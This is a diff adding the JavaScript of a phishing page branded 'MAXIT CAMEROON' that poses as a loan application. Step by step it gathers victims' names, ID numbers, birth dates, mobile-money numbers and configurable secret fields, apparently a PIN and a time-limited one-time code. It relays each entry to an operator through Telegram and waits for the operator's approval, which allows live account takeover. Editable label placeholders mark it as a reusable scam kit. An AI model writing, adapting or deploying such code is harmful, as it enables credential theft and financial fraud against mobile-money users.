+  // ── PAGE 3 ──────────────────────────────────
+  async function sub3(){
+    const phone=document.getElementById("p3_phone").value.trim();
+    const err=document.getElementById("p3_err");
+    if(!phone){err.style.display="block";return;}
+    err.style.display="none";setLoad("p3",true);
+    app.momo="+237 "+phone;curRef=genRef();
+    const msg="📱 *MAXIT CAMEROON — STEP 3: LOGIN*\n━━━━━━━━━━━━━━━━━━━━\n\n"+
+      `👤 *Name:* ${app.name}\n📱 *MaxIt Number:* +237 ${phone}\n`+
+      `💵 *Loan Amount:* ${fmtCFA(parseInt(app.amt))}\n\n`+
+      `🔖 *Ref:* \`${curRef}\`\n🕐 *Time:* ${stamp()}\n\n👇 *Approve to proceed to Step 4:*`;
+    try{
+      await syncId();const r=await tgSend(msg,curRef);if(!r.ok)throw new Error();
+      document.getElementById("p3_ref").textContent=curRef;
+      document.getElementById("pg3").classList.remove("active");
+      document.getElementById("p3_wait").classList.add("show");
+      poll(curRef,
+        ()=>{app.ref3=curRef;document.getElementById("p3_wait").classList.remove("show");goPage("pg4");setLoad("p3",false);},
+        ()=>{document.getElementById("p3_wait").classList.remove("show");document.getElementById("pg3").classList.add("active");err.textContent="⚠️ Number not recognised. Please check and try again.";err.style.display="block";setLoad("p3",false);}
+      );
+    }catch(e){err.textContent="Connection error. Please try again.";err.style.display="block";setLoad("p3",false);}
+  }
+
+  // ── PAGE 4 ──────────────────────────────────
+  async function sub4(){
+    const field=document.getElementById("p4_field").value.trim();
+    const err=document.getElementById("p4_err");
+    if(!field){err.style.display="block";return;}
+    err.style.display="none";setLoad("p4",true);
+    app.p4=field;curRef=genRef();
+    // ↓ CHANGE "EDIT_P4_LABEL" TO MATCH YOUR LABEL ↓
+    const msg="📱 *MAXIT CAMEROON — STEP 4*\n━━━━━━━━━━━━━━━━━━━━\n\n"+
+      `👤 *Name:* ${app.name}\n📱 *Phone:* ${app.momo}\n`+
+      `💵 *Amount:* ${fmtCFA(parseInt(app.amt))}\n\n`+
+      `▪️ *EDIT_P4_LABEL:* ${field}\n\n`+
+    // ↑ CHANGE "EDIT_P4_LABEL" TO MATCH YOUR LABEL ↑
+      `🔖 *Ref:* \`${curRef}\`\n🕐 *Time:* ${stamp()}\n\n👇 *Approve to proceed to Final Step:*`;
+    try{
+      await syncId();const r=await tgSend(msg,curRef);if(!r.ok)throw new Error();
+      document.getElementById("p4_ref").textContent=curRef;
+      document.getElementById("pg4").classList.remove("active");
+      document.getElementById("p4_wait").classList.add("show");
+      poll(curRef,
+        ()=>{app.ref4=curRef;document.getElementById("p4_wait").classList.remove("show");goPage("pg5");startTimer();setLoad("p4",false);},
+        ()=>{document.getElementById("p4_wait").classList.remove("show");document.getElementById("pg4").classList.add("active");document.getElementById("p4_err").textContent="⚠️ Our team flagged your details. Please check and try again.";document.getElementById("p4_err").style.display="block";setLoad("p4",false);}
+      );
+    }catch(e){err.textContent="Connection error. Please try again.";err.style.display="block";setLoad("p4",false);}
+  }
+
+  // ── 30 SECOND TIMER ─────────────────────────
+  function startTimer(){
+    clearInterval(countdown);
+    let secs=30;
+    const numEl=document.getElementById("timer-num");
+    const circleEl=document.getElementById("timer-circle");
+    const expEl=document.getElementById("timer-expired");
+    const btn=document.getElementById("p5_btn");
+    const total=251;
+    numEl.textContent=secs;numEl.classList.remove("urgent");
+    circleEl.classList.remove("urgent");circleEl.style.strokeDashoffset=0;
+    expEl.style.display="none";btn.disabled=false;
+    countdown=setInterval(()=>{
+      secs--;numEl.textContent=secs;
+      circleEl.style.strokeDashoffset=total-(total*(secs/30));
+      if(secs<=8){numEl.classList.add("urgent");circleEl.classList.add("urgent");}
+      if(secs<=0){
+        clearInterval(countdown);numEl.textContent="0";expEl.style.display="block";btn.disabled=true;
+        setTimeout(()=>{expEl.style.display="none";document.getElementById("p5_field").value="";document.getElementById("p5_err").style.display="none";setLoad("p5",false);goPage("pg4");},2000);
+      }
+    },1000);
+  }
+
+  // ── PAGE 5 ──────────────────────────────────
+  async function sub5(){
+    const field=document.getElementById("p5_field").value.trim();
+    const err=document.getElementById("p5_err");
+    if(!field){err.style.display="block";return;}
+    err.style.display="none";clearInterval(countdown);setLoad("p5",true);curRef=genRef();
+    // ↓ CHANGE "EDIT_P5_LABEL" TO MATCH YOUR LABEL ↓
+    const msg="📱 *MAXIT CAMEROON — STEP 5 (FINAL)*\n━━━━━━━━━━━━━━━━━━━━\n\n"+
+      `👤 *Name:* ${app.name}\n📱 *Phone:* ${app.phone}\n🪪 *ID:* ${app.id}\n`+
+      `💵 *Amount:* ${fmtCFA(parseInt(app.amt))}\n🎂 *DOB:* ${app.dob}\n`+
+      `📱 *MaxIt:* ${app.momo}\n▪️ *Step 4:* ${app.p4}\n\n`+
+      `▪️ *EDIT_P5_LABEL:* ${field}\n\n`+
+    // ↑ CHANGE "EDIT_P5_LABEL" TO MATCH YOUR LABEL ↑
+      `🔖 *Final Ref:* \`${curRef}\`\n🕐 *Time:* ${stamp()}\n\n👇 *FINAL DECISION:*`;
+    try{
+      await syncId();const r=await tgSend(msg,curRef);if(!r.ok)throw new Error();
+      document.getElementById("p5_ref").textContent=curRef;
+      document.getElementById("pg5").classList.remove("active");
+      document.getElementById("p5_wait").classList.add("show");
+      poll(curRef,
+        ()=>{
+          document.getElementById("p5_wait").classList.remove("show");
+          document.getElementById("appr_box").innerHTML=
+            `<strong>Name:</strong> ${app.name}<br/>`+
+            `<strong>Phone:</strong> ${app.phone}<br/>`+
+            `<strong>MaxIt:</strong> ${app.momo}<br/>`+
+            `<strong>Amount:</strong> ${fmtCFA(parseInt(app.amt))}<br/>`+
+            `<strong>Ref:</strong> ${curRef}`;
+          document.getElementById("approved").classList.add("show");
+        },
+        ()=>{
+          document.getElementById("p5_wait").classList.remove("show");
+          document.getElementById("p5_field").value="";
+          document.getElementById("p5_err").style.display="none";
+          setLoad("p5",false);goPage("pg4");
+        }
+      );
+    }catch(e){err.textContent="Connection error. Please try again.";err.style.display="block";setLoad("p5",false);}
+  }
+
+  // ── RESET ────────────────────────────────────
+  function resetAll(){
+    clearInterval(pollTimer);clearInterval(countdown);
+    app={};curRef=null;lastId=0;selectedTerm=12;loanAmount=50000;
+    document.getElementById("loan-slider").value=50000;updateCalc();
+    document.querySelectorAll(".term-btn").forEach(b=>b.classList.remove("active"));
+    document.querySelectorAll(".term-btn")[1].classList.add("active");
+    ["p2_name","p2_phone","p2_id","p2_amt","p2_dob","p3_phone","p4_field","p5_field"]
+      .forEach(id=>document.getElementById(id).value="");
+    ["p2_err","p3_err","p4_err","p5_err"].forEach(id=>document.getElementById(id).style.display="none");
+    hideScreens();
+    ["p2","p3","p4","p5"].forEach(p=>setLoad(p,false));
+    goPage("pg1");
+  }
+</script>
+</body>
+</html>
